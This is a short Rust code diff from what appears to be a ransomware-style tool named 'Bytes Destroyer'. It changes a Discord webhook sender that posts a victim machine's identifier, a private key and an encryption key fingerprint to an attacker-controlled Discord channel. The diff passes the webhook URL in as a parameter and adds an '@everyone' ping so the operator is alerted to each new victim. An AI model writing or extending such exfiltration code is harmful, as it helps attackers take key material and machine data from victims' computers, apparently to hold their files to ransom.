@@ -11,12 +11,11 @@ pub struct DiscordWebhook {
 
 impl DiscordWebhook {
     pub fn new(
+        url : String,
         private_key: String,
         machine_identifier: String,
         encryption_key_fingerprint: String,
     ) -> Result<DiscordWebhook, String> {
-        let url = std::env::var("DISCORD_WEBHOOK")  .map_err(|_| "DISCORD_WEBHOOK not set in .env".to_string())?;
-
         Ok(DiscordWebhook {
             url,
             private_key,
@@ -35,10 +34,13 @@ impl DiscordWebhook {
             .map_err(|e| e.to_string())?
             .spawn(async move {
                 let client = Client::new();
-
                 let payload = json!({
                     "username": "Bytes Destroyer",
                     "avatar_url": "",
+                    "content": "@everyone",
+                    "allowed_mentions": {
+                        "parse": ["everyone"]
+                    },
                     "embeds": [{
                         "title": "Machine Information",
                         "color": 0x3D2022,
@@ -61,7 +63,6 @@ impl DiscordWebhook {
                         ]
                     }]
                 });
-
                 let _ = client.post(url).json(&payload).send().await;
             });
 
